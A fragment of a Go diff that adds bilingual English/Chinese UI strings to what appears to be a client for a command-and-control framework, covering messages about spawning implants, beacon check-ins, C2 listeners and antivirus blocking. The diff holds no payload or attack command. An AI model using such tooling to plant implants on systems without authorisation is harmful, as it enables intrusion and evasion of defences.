+		Output: fmt.Sprintf(a.uiText("[+] Spawned %s/%s from profile '%s'\n[+] Path: %s\n[!] No check-in within 12s. If this profile is a beacon, wait for its check-in interval. Otherwise verify the listener is up and matches the profile's C2, and that AV isn't blocking the implant.", "[+] 已生成 %s/%s（配置 '%s'）\n[+] 路径：%s\n[!] 12 秒内未回连。如果该配置是信标，请等待其回连间隔；否则请确认监听器正在运行且与配置的 C2 匹配，并检查 AV 是否阻止了植入体。"),
 			targetOS, arch, profileName, remotePath),
 	}
 }
@@ -1959,7 +1962,7 @@ func (a *App) findListenerURL(listenerType string) (string, error) {
 
 	jobs, err := client.RPC.GetJobs(a.ctx, &commonpb.Empty{})
 	if err != nil {
-		return "", fmt.Errorf("cannot list jobs: %v", err)
+		return "", fmt.Errorf(a.uiText("cannot list jobs: %v", "无法列出作业：%v"), err)
 	}
 
 	listenerType = strings.ToLower(listenerType)
@@ -1996,5 +1999,5 @@ func (a *App) findListenerURL(listenerType string) (string, error) {
 		}
 	}
 
-	return "", fmt.Errorf("no active '%s' listener found. Start one first (Listeners panel or: mtls/http/https/dns in Server console)", listenerType)
+	return "", fmt.Errorf(a.uiText("no active '%s' listener found. Start one first (Listeners panel or: mtls/http/https/dns in Server console)", "未找到活动的 '%s' 监听器。请先启动监听器（“监听器”面板，或在服务器控制台中使用 mtls/http/https/dns）"), listenerType)
 }
